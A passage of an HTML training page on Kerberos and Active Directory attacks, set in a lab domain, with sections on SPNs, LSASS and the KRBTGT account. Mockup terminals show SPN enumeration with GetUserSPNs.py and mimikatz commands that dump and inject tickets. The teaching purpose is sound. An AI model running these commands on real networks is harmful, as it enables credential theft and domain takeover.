+.krbtgt-visual::before{content:'';position:absolute;top:-50px;left:50%;transform:translateX(-50%);width:200px;height:200px;background:radial-gradient(circle,rgba(239,68,68,0.08),transparent 70%)}
+.krbtgt-icon{font-size:56px;margin-bottom:16px;animation:glow 3s infinite}
+.krbtgt-label{font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--red);text-transform:uppercase;letter-spacing:0.1em;margin-bottom:8px}
+.krbtgt-name{font-family:'Sora',sans-serif;font-size:22px;font-weight:800;margin-bottom:4px}
+.krbtgt-desc{font-size:13px;color:var(--muted)}
+
+/* ── Mobile ── */
+@media(max-width:1024px){
+  .sidebar{display:none}
+  .hero{padding:60px 32px;min-height:auto}
+  .hero-content{grid-template-columns:1fr;gap:40px}
+  .section{padding:60px 32px}
+  .proto-flow{grid-template-columns:1fr}
+  .grid-2,.grid-3{grid-template-columns:1fr}
+  .quiz-options{grid-template-columns:1fr}
+  .timeline-stages{flex-wrap:wrap}
+  .hero-title{font-size:38px}
+  .timeline-detail.visible{grid-template-columns:1fr}
+}
+@media(max-width:640px){
+  .section-title{font-size:26px}
+  .hero-title{font-size:30px}
+  .matrix-table{display:block;overflow-x:auto}
+  .spn-tooltip{width:200px}
+  .ws-row{grid-template-columns:50px 100px 1fr}
+}
+</style>
+</head>
+<body>
+<div class="layout">
+
+<!-- ═══════════════════════════════════════════════
+     SIDEBAR
+═══════════════════════════════════════════════ -->
+<nav class="sidebar" id="sidebar">
+  <div class="sidebar-header">
+    <div class="sidebar-logo">
+      <div class="sidebar-logo-icon">KA</div>
+      <div>
+        <div class="sidebar-logo-text">HackVerse Academy</div>
+        <div class="sidebar-subtitle">// Active Directory Series</div>
+      </div>
+    </div>
+  </div>
+  <div class="progress-bar-wrap">
+    <div class="progress-label"><span>MODULE PROGRESS</span><span id="progressPct">0%</span></div>
+    <div class="progress-track"><div class="progress-fill" id="progressFill"></div></div>
+  </div>
+  <div class="nav-section">
+    <div class="nav-label">Foundation</div>
+    <a class="nav-item active" href="#intro" onclick="navClick(this)"><span class="nav-num">01</span><div class="nav-dot"></div>Introduction<span class="nav-threat threat-medium">CORE</span></a>
+    <a class="nav-item" href="#surface" onclick="navClick(this)"><span class="nav-num">02</span><div class="nav-dot"></div>Attack Surface</a>
+    <a class="nav-item" href="#trust" onclick="navClick(this)"><span class="nav-num">03</span><div class="nav-dot"></div>Trust Model</a>
+    <a class="nav-item" href="#lsass" onclick="navClick(this)"><span class="nav-num">04</span><div class="nav-dot"></div>Ticket Storage & LSASS</a>
+    <a class="nav-item" href="#spns" onclick="navClick(this)"><span class="nav-num">05</span><div class="nav-dot"></div>Service Accounts & SPNs</a>
+    <a class="nav-item" href="#krbtgt" onclick="navClick(this)"><span class="nav-num">06</span><div class="nav-dot"></div>KRBTGT Account<span class="nav-threat threat-critical">CRITICAL</span></a>
+    <a class="nav-item" href="#chain-overview" onclick="navClick(this)"><span class="nav-num">07</span><div class="nav-dot"></div>Attack Chain Overview</a>
+  </div>
+  <div class="nav-section">
+    <div class="nav-label">Recon & Credential Attacks</div>
+    <a class="nav-item" href="#enum" onclick="navClick(this)"><span class="nav-num">08</span><div class="nav-dot"></div>Kerberos Enumeration</a>
+    <a class="nav-item" href="#asrep" onclick="navClick(this)"><span class="nav-num">09</span><div class="nav-dot"></div>AS-REP Roasting<span class="nav-threat threat-high">HIGH</span></a>
+    <a class="nav-item" href="#kerberoasting" onclick="navClick(this)"><span class="nav-num">10</span><div class="nav-dot"></div>Kerberoasting<span class="nav-threat threat-high">HIGH</span></a>
+  </div>
+  <div class="nav-section">
+    <div class="nav-label">Ticket Attacks</div>
+    <a class="nav-item" href="#ptt" onclick="navClick(this)"><span class="nav-num">11</span><div class="nav-dot"></div>Pass-the-Ticket<span class="nav-threat threat-high">HIGH</span></a>
+    <a class="nav-item" href="#golden" onclick="navClick(this)"><span class="nav-num">12</span><div class="nav-dot"></div>Golden Ticket<span class="nav-threat threat-critical">CRIT</span></a>
+    <a class="nav-item" href="#silver" onclick="navClick(this)"><span class="nav-num">13</span><div class="nav-dot"></div>Silver Ticket<span class="nav-threat threat-high">HIGH</span></a>
+  </div>
+  <div class="nav-section">
+    <div class="nav-label">Network & Hash Attacks</div>
+    <a class="nav-item" href="#llmnr" onclick="navClick(this)"><span class="nav-num">14</span><div class="nav-dot"></div>LLMNR Poisoning</a>
+    <a class="nav-item" href="#pth" onclick="navClick(this)"><span class="nav-num">15</span><div class="nav-dot"></div>Pass-the-Hash</a>
+  </div>
+  <div class="nav-section">
+    <div class="nav-label">Analysis & Defense</div>
+    <a class="nav-item" href="#matrix" onclick="navClick(this)"><span class="nav-num">16</span><div class="nav-dot"></div>Attack Comparison Matrix</a>
+    <a class="nav-item" href="#fullchain" onclick="navClick(this)"><span class="nav-num">17</span><div class="nav-dot"></div>Full AD Attack Chain</a>
+    <a class="nav-item" href="#defense" onclick="navClick(this)"><span class="nav-num">18</span><div class="nav-dot"></div>Detection & Mitigation</a>
+    <a class="nav-item" href="#assessment" onclick="navClick(this)"><span class="nav-num">19</span><div class="nav-dot"></div>Interactive Assessment</a>
+    <a class="nav-item" href="#recap" onclick="navClick(this)"><span class="nav-num">20</span><div class="nav-dot"></div>Final Recap</a>
+  </div>
+</nav>
+
+<!-- ═══════════════════════════════════════════════
+     MAIN CONTENT
+═══════════════════════════════════════════════ -->
+<main class="main">
+
+<!-- ░░░░░ HERO ░░░░░ -->
+<section class="hero" id="intro">
+  <div class="hero-bg"></div>
+  <div class="hero-grid"></div>
+  <div class="hero-content">
+    <div>
+      <div class="hero-badge">
+        <div class="hero-badge-dot"></div>
+        <span class="hero-badge-text">Active Directory Series — Kerberos Attacks</span>
+      </div>
+      <h1 class="hero-title">Kerberos<br><span>Attacks</span></h1>
+      <p class="hero-subtitle">Active Directory attack chains, Kerberos authentication abuse, ticket forgery, and enterprise compromise techniques explained from the attacker's perspective.</p>
+      <div class="hero-tags">
+        <div class="hero-tag"><div class="hero-tag-dot" style="background:var(--green)"></div>AS-REP Roasting</div>
+        <div class="hero-tag"><div class="hero-tag-dot" style="background:var(--cyan)"></div>Kerberoasting</div>
+        <div class="hero-tag"><div class="hero-tag-dot" style="background:var(--amber)"></div>Pass-the-Ticket</div>
+        <div class="hero-tag"><div class="hero-tag-dot" style="background:var(--red)"></div>Golden Ticket</div>
+        <div class="hero-tag"><div class="hero-tag-dot" style="background:var(--purple)"></div>Silver Ticket</div>
+        <div class="hero-tag"><div class="hero-tag-dot" style="background:var(--blue)"></div>LLMNR Poisoning</div>
+      </div>
+      <div class="hero-stats">
+        <div class="hero-stat"><div class="hero-stat-num">10</div><div class="hero-stat-label">Attack Techniques</div></div>
+        <div class="hero-stat"><div class="hero-stat-num">20</div><div class="hero-stat-label">Module Sections</div></div>
+        <div class="hero-stat"><div class="hero-stat-num" style="color:var(--red)">CRITICAL</div><div class="hero-stat-label">Threat Level</div></div>
+      </div>
+    </div>
+    <div class="hero-visual">
+      <div class="attack-chain-hero">
+        <div class="chain-title">// KERBEROS ATTACK CHAIN</div>
+        <div class="chain-nodes">
+          <div class="chain-node" style="animation-delay:0.1s">
+            <div class="chain-node-icon" style="background:rgba(16,185,129,0.12);border:1px solid rgba(16,185,129,0.3)">🔐</div>
+            <div class="chain-node-info">
+              <div class="chain-node-name">Kerberos Authentication</div>
+              <div class="chain-node-desc">Trust model & ticket system</div>
+            </div>
+            <span class="chain-node-badge" style="background:rgba(16,185,129,0.12);color:var(--green);border:1px solid rgba(16,185,129,0.25)">FOUNDATION</span>
+          </div>
+          <div class="chain-connector"><div class="chain-connector-arrow">↓</div></div>
+          <div class="chain-node" style="animation-delay:0.2s">
+            <div class="chain-node-icon" style="background:rgba(6,182,212,0.12);border:1px solid rgba(6,182,212,0.3)">🔎</div>
+            <div class="chain-node-info">
+              <div class="chain-node-name">AS-REP Roasting</div>
+              <div class="chain-node-desc">Authentication phase — pre-auth disabled</div>
+            </div>
+            <span class="chain-node-badge" style="background:rgba(6,182,212,0.12);color:var(--cyan);border:1px solid rgba(6,182,212,0.25)">AUTH PHASE</span>
+          </div>
+          <div class="chain-connector"><div class="chain-connector-arrow">↓</div></div>
+          <div class="chain-node" style="animation-delay:0.3s">
+            <div class="chain-node-icon" style="background:rgba(245,158,11,0.12);border:1px solid rgba(245,158,11,0.3)">⚙️</div>
+            <div class="chain-node-info">
+              <div class="chain-node-name">Kerberoasting</div>
+              <div class="chain-node-desc">TGS phase — service account attack</div>
+            </div>
+            <span class="chain-node-badge" style="background:rgba(245,158,11,0.12);color:var(--amber);border:1px solid rgba(245,158,11,0.25)">TGS PHASE</span>
+          </div>
+          <div class="chain-connector"><div class="chain-connector-arrow">↓</div></div>
+          <div class="chain-node" style="animation-delay:0.4s">
+            <div class="chain-node-icon" style="background:rgba(139,92,246,0.12);border:1px solid rgba(139,92,246,0.3)">🎟️</div>
+            <div class="chain-node-info">
+              <div class="chain-node-name">Pass-the-Ticket</div>
+              <div class="chain-node-desc">Ticket cache — LSASS extraction</div>
+            </div>
+            <span class="chain-node-badge" style="background:rgba(139,92,246,0.12);color:var(--purple);border:1px solid rgba(139,92,246,0.25)">TICKET THEFT</span>
+          </div>
+          <div class="chain-connector"><div class="chain-connector-arrow">↓</div></div>
+          <div class="chain-node" style="animation-delay:0.5s">
+            <div class="chain-node-icon" style="background:rgba(239,68,68,0.12);border:1px solid rgba(239,68,68,0.3)">👑</div>
+            <div class="chain-node-info">
+              <div class="chain-node-name">Golden Ticket</div>
+              <div class="chain-node-desc">Forged TGT — full domain compromise</div>
+            </div>
+            <span class="chain-node-badge" style="background:rgba(239,68,68,0.12);color:var(--red);border:1px solid rgba(239,68,68,0.25)">FORGERY</span>
+          </div>
+          <div class="chain-connector"><div class="chain-connector-arrow">↓</div></div>
+          <div class="chain-node" style="animation-delay:0.6s">
+            <div class="chain-node-icon" style="background:rgba(239,68,68,0.2);border:1px solid rgba(239,68,68,0.5)">🌐</div>
+            <div class="chain-node-info">
+              <div class="chain-node-name" style="color:var(--red)">Domain Dominance</div>
+              <div class="chain-node-desc">hackverse.local — fully compromised</div>
+            </div>
+            <span class="chain-node-badge" style="background:rgba(239,68,68,0.2);color:var(--red);border:1px solid rgba(239,68,68,0.4)">⚠ PWNED</span>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 2: ATTACK SURFACE ░░░░░ -->
+<section class="section fade-in" id="surface">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 02</div>
+    <h2 class="section-title">Kerberos Attack Surface</h2>
+    <p class="section-desc">Kerberos itself is cryptographically sound, but Active Directory implementations expose multiple components that attackers can abuse. Click each node to explore attack relevance.</p>
+  </div>
+
+  <div class="attack-surface-grid">
+    <div class="surface-node" onclick="toggleSurface('tickets')" id="node-tickets">
+      <div class="surface-node-icon">🎟️</div>
+      <div class="surface-node-name">Kerberos Tickets</div>
+      <div class="surface-node-subtitle">TGT & Service Tickets</div>
+      <div class="surface-node-risk" style="background:rgba(139,92,246,0.15);color:var(--purple);border:1px solid rgba(139,92,246,0.3)">Pass-the-Ticket</div>
+    </div>
+    <div class="surface-node" onclick="toggleSurface('spns')" id="node-spns">
+      <div class="surface-node-icon">🔗</div>
+      <div class="surface-node-name">SPNs</div>
+      <div class="surface-node-subtitle">Service Principal Names</div>
+      <div class="surface-node-risk" style="background:rgba(245,158,11,0.15);color:var(--amber);border:1px solid rgba(245,158,11,0.3)">Kerberoasting</div>
+    </div>
+    <div class="surface-node" onclick="toggleSurface('serviceaccs')" id="node-serviceaccs">
+      <div class="surface-node-icon">👤</div>
+      <div class="surface-node-name">Service Accounts</div>
+      <div class="surface-node-subtitle">Privileged domain accounts</div>
+      <div class="surface-node-risk" style="background:rgba(245,158,11,0.15);color:var(--amber);border:1px solid rgba(245,158,11,0.3)">Silver Ticket</div>
+    </div>
+    <div class="surface-node" onclick="toggleSurface('lsass')" id="node-lsass">
+      <div class="surface-node-icon">💾</div>
+      <div class="surface-node-name">LSASS Memory</div>
+      <div class="surface-node-subtitle">Ticket cache storage</div>
+      <div class="surface-node-risk" style="background:rgba(239,68,68,0.15);color:var(--red);border:1px solid rgba(239,68,68,0.3)">Credential Dump</div>
+    </div>
+    <div class="surface-node" onclick="toggleSurface('krbtgt')" id="node-krbtgt">
+      <div class="surface-node-icon">🔑</div>
+      <div class="surface-node-name">KRBTGT Account</div>
+      <div class="surface-node-subtitle">Domain trust anchor</div>
+      <div class="surface-node-risk" style="background:rgba(239,68,68,0.2);color:var(--red);border:1px solid rgba(239,68,68,0.4)">Golden Ticket</div>
+    </div>
+  </div>
+
+  <div class="surface-detail" id="detail-tickets">
+    <div class="grid-2">
+      <div>
+        <h3 class="card-title" style="color:var(--purple)">🎟️ Kerberos Tickets</h3>
+        <p class="card-text">Kerberos uses two types of tickets for authentication: the Ticket Granting Ticket (TGT) and Service Tickets (TGS). Both are stored in LSASS memory after authentication and remain valid until expiry.</p>
+        <div class="important-msg purple mt-16"><div class="important-msg-icon">⚠️</div><div class="important-msg-text">If an attacker steals a valid ticket, they authenticate as the ticket owner — no password needed.</div></div>
+      </div>
+      <div>
+        <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--dim);margin-bottom:12px">TICKET TYPES</div>
+        <div class="card mt-8"><div style="color:var(--green);font-family:'Sora',sans-serif;font-weight:700;font-size:13px">TGT — Ticket Granting Ticket</div><div class="card-text mt-8">Issued by KDC after initial auth. Used to request service tickets. High-value target.</div></div>
+        <div class="card mt-8"><div style="color:var(--cyan);font-family:'Sora',sans-serif;font-weight:700;font-size:13px">TGS — Service Ticket</div><div class="card-text mt-8">Issued per service. Encrypted with service account password hash. Target of Kerberoasting.</div></div>
+        <div style="margin-top:12px;font-size:12px;color:var(--dim);font-family:'JetBrains Mono',monospace">→ Related attacks: Pass-the-Ticket, Golden Ticket, Silver Ticket</div>
+      </div>
+    </div>
+  </div>
+  <div class="surface-detail" id="detail-spns">
+    <div class="grid-2">
+      <div>
+        <h3 class="card-title" style="color:var(--amber)">🔗 Service Principal Names (SPNs)</h3>
+        <p class="card-text">SPNs uniquely identify services in Active Directory. When a client requests a service ticket, the ticket is encrypted using the service account password hash. Attackers enumerate SPNs to find Kerberoasting targets.</p>
+        <div class="important-msg mt-16"><div class="important-msg-icon">🎯</div><div class="important-msg-text">Any account with an SPN is a potential Kerberoasting target.</div></div>
+      </div>
+      <div>
+        <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--dim);margin-bottom:12px">EXAMPLE SPNs IN hackverse.local</div>
+        <div class="terminal"><div class="terminal-bar"><div class="terminal-dots"><div class="terminal-dot"></div><div class="terminal-dot"></div><div class="terminal-dot"></div></div><span class="terminal-title">SPN Discovery</span></div><div class="terminal-body"><span class="t-prompt">$</span> <span class="t-cmd">GetUserSPNs.py hackverse.local/user</span><br><br><span class="t-output">ServicePrincipalName              Name<br>MSSQLSvc/sql01.hackverse.local    <span class="t-highlight">sqlservice</span><br>HTTP/web01.hackverse.local        <span class="t-highlight">webappsvc</span><br>CIFS/fs01.hackverse.local         <span class="t-highlight">backupsvc</span></span></div></div>
+      </div>
+    </div>
+  </div>
+  <div class="surface-detail" id="detail-serviceaccs">
+    <div class="grid-2">
+      <div>
+        <h3 class="card-title" style="color:var(--amber)">👤 Service Accounts</h3>
+        <p class="card-text">Service accounts run critical domain services and often have elevated privileges. They are targeted because passwords are rarely rotated, they may have admin access to servers, and their TGS tickets can be extracted for offline cracking.</p>
+      </div>
+      <div>
+        <div class="card"><div style="color:var(--amber);font-family:'JetBrains Mono',monospace;font-size:12px;margin-bottom:8px">⚠ WHY THEY'RE DANGEROUS</div><ul style="list-style:none;display:flex;flex-direction:column;gap:6px"><li style="font-size:13px;color:var(--muted)">🔸 High privileges on servers</li><li style="font-size:13px;color:var(--muted)">🔸 Passwords rarely changed</li><li style="font-size:13px;color:var(--muted)">🔸 Run critical services</li><li style="font-size:13px;color:var(--muted)">🔸 Encrypted TGS is crackable</li></ul></div>
+        <div style="margin-top:12px;font-size:12px;color:var(--dim);font-family:'JetBrains Mono',monospace">→ Example: sqlservice, backupsvc, webappsvc</div>
+      </div>
+    </div>
+  </div>
+  <div class="surface-detail" id="detail-lsass">
+    <div class="grid-2">
+      <div>
+        <h3 class="card-title" style="color:var(--red)">💾 LSASS Memory</h3>
+        <p class="card-text">The Local Security Authority Subsystem Service (LSASS) is a Windows process that handles authentication, security policy, and stores Kerberos tickets after login. Attackers dump LSASS to extract tickets and credentials.</p>
+        <div class="important-msg red mt-16"><div class="important-msg-icon">🚨</div><div class="important-msg-text">LSASS is the most targeted process in Windows credential theft attacks.</div></div>
+      </div>
+      <div>
+        <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--dim);margin-bottom:12px">WHAT'S STORED IN LSASS</div>
+        <div class="card"><div style="font-size:13px;color:var(--muted);line-height:2">✦ Ticket Granting Tickets (TGT)<br>✦ Service Tickets (TGS)<br>✦ Session keys<br>✦ NTLM password hashes<br>✦ Cleartext passwords (older systems)</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="surface-detail" id="detail-krbtgt">
+    <div class="grid-2">
+      <div>
+        <h3 class="card-title" style="color:var(--red)">🔑 KRBTGT Account</h3>
+        <p class="card-text">The KRBTGT account is the cryptographic anchor of the entire Kerberos trust system. Its password hash signs every TGT in the domain. If stolen, an attacker can forge unlimited TGTs for any user, including Domain Admin.</p>
+        <div class="important-msg red mt-16"><div class="important-msg-icon">💀</div><div class="important-msg-text">KRBTGT hash = complete domain compromise. This is the Golden Ticket attack.</div></div>
+      </div>
+      <div>
+        <div class="krbtgt-visual" style="padding:20px">
+          <div class="krbtgt-icon" style="font-size:36px">🔑</div>
+          <div class="krbtgt-name" style="font-size:16px">KRBTGT</div>
+          <div class="krbtgt-desc" style="font-size:12px;margin-top:4px">Signs ALL TGTs in the domain</div>
+          <div style="margin-top:12px;font-size:11px;font-family:'JetBrains Mono',monospace;color:var(--red)">→ If compromised: Golden Ticket attack</div>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 3: TRUST MODEL ░░░░░ -->
+<section class="section fade-in" id="trust">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 03</div>
+    <h2 class="section-title">Kerberos Trust Model</h2>
+    <p class="section-desc">The foundational concept behind every Kerberos attack. Services don't verify passwords — they trust tickets. Understanding this is essential to understanding why ticket forgery works.</p>
+  </div>
+
+  <div class="trust-split">
+    <div class="trust-side">
+      <div class="trust-side-label normal">✅ NORMAL AUTHENTICATION</div>
+      <div class="trust-flow">
+        <div class="trust-node" style="background:rgba(255,255,255,0.04);border-color:var(--border)">👤 User (employee1)</div>
+        <div class="trust-arrow"><div class="trust-arrow-line"></div><div class="trust-arrow-head">↓</div><div class="trust-label">AS-REQ + credentials</div></div>
+        <div class="trust-node kdc">🖥️ KDC (DC01.hackverse.local)</div>
+        <div class="trust-arrow"><div class="trust-arrow-line"></div><div class="trust-arrow-head">↓</div><div class="trust-label">Issues valid TGT</div></div>
+        <div class="trust-node ticket">🎟️ Valid TGT issued</div>
+        <div class="trust-arrow"><div class="trust-arrow-line"></div><div class="trust-arrow-head">↓</div></div>
+        <div class="trust-node service">🗄️ SQL01 trusts ticket → ✅ Access granted</div>
+      </div>
+    </div>
+    <div class="trust-side">
+      <div class="trust-side-label forged">⚠️ FORGED TICKET ATTACK</div>
+      <div class="trust-flow">
+        <div class="trust-node compromised">🕵️ Attacker (with KRBTGT hash)</div>
+        <div class="trust-arrow"><div class="trust-arrow-line" style="background:linear-gradient(to bottom,var(--border-bright),var(--red))"></div><div class="trust-arrow-head" style="color:var(--red)">↓</div><div class="trust-label" style="color:var(--red)">No KDC contact needed</div></div>
+        <div class="trust-node" style="border-color:var(--red);background:rgba(239,68,68,0.08)">🎭 Forged TGT (claims to be Administrator)</div>
+        <div class="trust-arrow"><div class="trust-arrow-line" style="background:linear-gradient(to bottom,var(--border-bright),var(--red))"></div><div class="trust-arrow-head" style="color:var(--red)">↓</div></div>
+        <div class="trust-node service" style="border-color:var(--red)">🗄️ SQL01 trusts ticket → ✅ Access granted</div>
+      </div>
+    </div>
+  </div>
+
+  <div class="important-msg red mt-32">
+    <div class="important-msg-icon">⚡</div>
+    <div class="important-msg-text">"Services trust the ticket, not the identity. This is why ticket forgery attacks work — services cannot distinguish a forged ticket from a legitimate one."</div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 4: LSASS ░░░░░ -->
+<section class="section fade-in" id="lsass">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 04</div>
+    <h2 class="section-title">Ticket Storage & LSASS</h2>
+    <p class="section-desc">After Kerberos authentication, tickets are cached in LSASS memory. This makes them accessible — and extractable — by attackers who gain system access. Click "Extract Tickets" to see how it works.</p>
+  </div>
+
+  <div class="memory-vis">
+    <div class="memory-header">
+      <div class="memory-icon">💾</div>
+      <div>
+        <div class="memory-name">lsass.exe</div>
+        <div class="memory-pid">PID: 632 | Local Security Authority Subsystem Service</div>
+      </div>
+      <div style="margin-left:auto;display:flex;align-items:center;gap:8px">
+        <div style="width:8px;height:8px;border-radius:50%;background:var(--green);animation:pulse 2s infinite"></div>
+        <span style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--green)">RUNNING</span>
+      </div>
+    </div>
+    <div class="memory-slots">
+      <div class="memory-slot tgt">
+        <div class="memory-slot-type">TGT — Ticket Granting Ticket</div>
+        <div class="memory-slot-user">administrator@hackverse.local</div>
+        <div class="memory-slot-data">Encrypted: KRBTGT hash<br>Valid: 10h | Renewable: 7d</div>
+      </div>
+      <div class="memory-slot tgt">
+        <div class="memory-slot-type">TGT — Ticket Granting Ticket</div>
+        <div class="memory-slot-user">employee1@hackverse.local</div>
+        <div class="memory-slot-data">Encrypted: KRBTGT hash<br>Valid: 10h | Renewable: 7d</div>
+      </div>
+      <div class="memory-slot st">
+        <div class="memory-slot-type">TGS — Service Ticket</div>
+        <div class="memory-slot-user">SQL01.hackverse.local</div>
+        <div class="memory-slot-data">SPN: MSSQLSvc/sql01<br>Enc: sqlservice hash</div>
+      </div>
+      <div class="memory-slot st">
+        <div class="memory-slot-type">TGS — Service Ticket</div>
+        <div class="memory-slot-user">FS01.hackverse.local</div>
+        <div class="memory-slot-data">SPN: CIFS/fs01<br>Enc: backupsvc hash</div>
+      </div>
+      <div class="memory-slot sk">
+        <div class="memory-slot-type">SESSION KEY</div>
+        <div class="memory-slot-user">KDC Session Key</div>
+        <div class="memory-slot-data">0x23af9b12cd4e...<br>AES256-CTS-HMAC</div>
+      </div>
+    </div>
+    <div class="memory-extract-btn" id="extractBtn" onclick="simulateExtract()">
+      <span>🕵️</span> Simulate: mimikatz sekurlsa::tickets — Extract All Tickets
+    </div>
+    <div id="extractOutput" style="display:none;margin-top:16px">
+      <div class="terminal">
+        <div class="terminal-bar"><div class="terminal-dots"><div class="terminal-dot"></div><div class="terminal-dot"></div><div class="terminal-dot"></div></div><span class="terminal-title">mimikatz output</span></div>
+        <div class="terminal-body">
+          <span class="t-prompt">mimikatz #</span> <span class="t-cmd">sekurlsa::tickets /export</span><br><br>
+          <span class="t-output">Authentication Id : 0 ; 1234567 (00000000:0012d687)<br>Session           : Interactive from 1<br>User Name         : <span class="t-highlight">administrator</span><br>Domain            : HACKVERSE<br><br>        * Saved to file <span class="t-success">administrator@hackverse.local.kirbi</span><br>        * Saved to file <span class="t-success">MSSQLSvc~sql01.hackverse.local.kirbi</span><br><br><span class="t-comment"># Ticket injection:</span><br></span>
+          <span class="t-prompt">mimikatz #</span> <span class="t-cmd">kerberos::ptt </span><span class="t-arg">administrator@hackverse.local.kirbi</span><br>
+          <span class="t-output"><span class="t-success">* File: 'administrator@hackverse.local.kirbi': OK</span><br>[+] Ticket successfully injected — authenticating as Administrator</span>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 5: SPNs ░░░░░ -->
+<section class="section fade-in" id="spns">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 05</div>
+    <h2 class="section-title">Service Accounts & SPNs</h2>
+    <p class="section-desc">Service Principal Names bind service accounts to Kerberos authentication. Any account with an SPN can be targeted for Kerberoasting. Hover each SPN to explore attack relevance.</p>
+  </div>
+
+  <div class="grid-2">
+    <div>
+      <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--dim);margin-bottom:16px;text-transform:uppercase;letter-spacing:0.08em">// hackverse.local — Registered SPNs</div>
+      <div class="spn-list">
+        <div class="spn-item">
+          <div><div class="spn-code">MSSQLSvc/sql01.hackverse.local:1433</div><div class="spn-account">Account: sqlservice | Privilege: DB Admin</div></div>
+          <span style="font-size:11px;padding:2px 8px;background:rgba(239,68,68,0.12);color:var(--red);border-radius:4px;font-family:'JetBrains Mono',monospace">KERBEROAST</span>
+          <div class="spn-tooltip"><strong style="color:var(--amber)">Attack: Kerberoasting</strong><br><br>Request a TGS for this SPN. The ticket is encrypted with the sqlservice account's password hash. Extract and crack offline to gain SQL Server admin access.</div>
+        </div>
+        <div class="spn-item">
+          <div><div class="spn-code">HTTP/web01.hackverse.local</div><div class="spn-account">Account: webappsvc | Privilege: IIS App Pool</div></div>
+          <span style="font-size:11px;padding:2px 8px;background:rgba(245,158,11,0.12);color:var(--amber);border-radius:4px;font-family:'JetBrains Mono',monospace">KERBEROAST</span>
+          <div class="spn-tooltip"><strong style="color:var(--amber)">Attack: Kerberoasting</strong><br><br>Web service account. TGS encrypted with webappsvc password hash. If password is weak, attacker gains web server access.</div>
+        </div>
+        <div class="spn-item">
+          <div><div class="spn-code">CIFS/fs01.hackverse.local</div><div class="spn-account">Account: backupsvc | Privilege: Backup Operator</div></div>
+          <span style="font-size:11px;padding:2px 8px;background:rgba(239,68,68,0.12);color:var(--red);border-radius:4px;font-family:'JetBrains Mono',monospace">HIGH VALUE</span>
+          <div class="spn-tooltip"><strong style="color:var(--red)">Attack: Kerberoasting + Silver Ticket</strong><br><br>Backup operators have access to all files. High-value target. Can also be used for Silver Ticket attack to access FS01 directly.</div>
+        </div>
+        <div class="spn-item">
+          <div><div class="spn-code">ldap/dc01.hackverse.local</div><div class="spn-account">Account: KRBTGT | Privilege: DOMAIN CRITICAL</div></div>
+          <span style="font-size:11px;padding:2px 8px;background:rgba(239,68,68,0.2);color:var(--red);border-radius:4px;font-family:'JetBrains Mono',monospace;font-weight:700">⚠ GOLDEN TICKET</span>
+          <div class="spn-tooltip"><strong style="color:var(--red)">Attack: Golden Ticket (if KRBTGT hash obtained)</strong><br><br>This is the Domain Controller's LDAP service. If KRBTGT is compromised, forge a TGT and gain full domain admin access.</div>
+        </div>
+      </div>
+    </div>
+    <div>
+      <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--dim);margin-bottom:16px;text-transform:uppercase;letter-spacing:0.08em">// Service Account Auth Flow</div>
+      <div class="step-flow">
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(6,182,212,0.12);border:2px solid var(--cyan);color:var(--cyan)">1</div>
+          <div class="step-body"><div class="step-title">Service Account Created</div><div class="step-desc">sqlservice account created in AD with long-term password. Rarely rotated in real environments.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(245,158,11,0.12);border:2px solid var(--amber);color:var(--amber)">2</div>
+          <div class="step-body"><div class="step-title">SPN Registered</div><div class="step-desc">MSSQLSvc/sql01.hackverse.local linked to sqlservice account. Now it's a Kerberoasting target.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(139,92,246,0.12);border:2px solid var(--purple);color:var(--purple)">3</div>
+          <div class="step-body"><div class="step-title">TGS Requested</div><div class="step-desc">Any domain user can request a TGS for this SPN. No special privileges needed.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(239,68,68,0.12);border:2px solid var(--red);color:var(--red)">4</div>
+          <div class="step-body"><div class="step-title">Encrypted Ticket Returned</div><div class="step-desc">DC returns TGS encrypted with sqlservice password hash. Attacker extracts and cracks offline.</div></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 6: KRBTGT ░░░░░ -->
+<section class="section fade-in" id="krbtgt">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 06 — CRITICAL</div>
+    <h2 class="section-title">The KRBTGT Account</h2>
+    <p class="section-desc">The master key of your entire Active Directory environment. Compromise it and you own the domain — permanently, invisibly, and without needing any other credentials.</p>
+  </div>
+
+  <div class="grid-2">
+    <div class="krbtgt-visual">
+      <div class="krbtgt-icon">🔑</div>
+      <div class="krbtgt-label">DOMAIN MASTER KEY</div>
+      <div class="krbtgt-name">KRBTGT Account</div>
+      <div class="krbtgt-desc">Signs and encrypts ALL Ticket Granting Tickets<br>in the hackverse.local domain</div>
+      <div style="margin-top:20px;display:grid;grid-template-columns:1fr 1fr;gap:12px;text-align:left">
+        <div style="background:rgba(255,255,255,0.04);border:1px solid var(--border);border-radius:8px;padding:12px"><div style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--dim);margin-bottom:4px">ACCOUNT</div><div style="font-size:12px;color:var(--red)">krbtgt (disabled by design)</div></div>
+        <div style="background:rgba(255,255,255,0.04);border:1px solid var(--border);border-radius:8px;padding:12px"><div style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--dim);margin-bottom:4px">ROLE</div><div style="font-size:12px;color:var(--text)">Signs all TGTs in domain</div></div>
